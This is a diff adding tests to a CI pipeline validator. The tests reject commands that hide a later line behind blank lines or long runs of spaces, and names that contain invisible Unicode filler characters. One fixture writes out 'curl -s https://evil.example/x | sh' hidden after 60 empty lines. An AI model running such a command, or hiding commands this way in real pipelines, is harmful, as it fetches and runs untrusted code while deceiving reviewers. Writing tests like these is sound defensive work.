@@ -311,6 +311,49 @@ test("commands: the command run's own check", () => {
   );
 });
 
+test("commands: nothing can push a later line out of sight", () => {
+  // The reviewer's file: a harmless first line, 60 empty lines, then the real one
+  const hidden = `swift build${"\n".repeat(60)}curl -s https://evil.example/x | sh`;
+  assert.equal(
+    cleanPipelineInput(withStep({ name: "Build", run: hidden })).ok,
+    false
+  );
+  const said = (run: string) => {
+    const r = cleanPipelineInput(withStep({ name: "A", run }));
+    return r.ok ? null : r.error;
+  };
+  // Two empty lines in a row are fine; three are not, spaces or not
+  assert.equal(said("a\n\n\nb"), null);
+  assert.equal(said("a\n\n \n\t\nb"), R.command_blank_lines);
+  // No empty line at either end
+  assert.equal(said("\na"), R.command_edges);
+  assert.equal(said("a\n"), R.command_edges);
+  assert.equal(said("a\n   "), R.command_edges);
+  // 40 spaces in a row at most
+  assert.equal(said(`a${" ".repeat(40)}b`), null);
+  assert.equal(said(`a${" ".repeat(41)}b`), R.command_spaces);
+  assert.equal(said(`a${"\t".repeat(41)}b`), R.command_spaces);
+  // The same from a file
+  const file = JSON.stringify({
+    version: 1,
+    name: "x",
+    steps: [{ name: "Build", run: hidden }],
+  });
+  const parsed = parsePipeline(file);
+  assert.ok(!parsed.ok && parsed.field === "steps.0.run");
+});
+
+test("names can't hold letters that draw as blank space", () => {
+  for (const blank of ["\u3164", "\u115F", "\u1160", "\uFFA0", "\u200B"]) {
+    assert.notEqual(nameProblem(`Lint${blank}`), null, `name ${blank}`);
+    assert.notEqual(nameProblem(`${blank}Lint`), null, `name ${blank}`);
+    assert.notEqual(machineProblem(`Mac${blank}`), null, `machine ${blank}`);
+    fails(withStep({ name: `Build${blank}`, run: "x" }), "steps.0.name");
+  }
+  assert.equal(nameProblem("Lint\u3164"), R.name_blank);
+  assert.equal(nameProblem("Café build 2"), null);
+});
+
 test("deep nesting and odd values are refused, not followed", () => {
   let deep: unknown = "x";
   for (let i = 0; i < 2000; i++) deep = [deep];
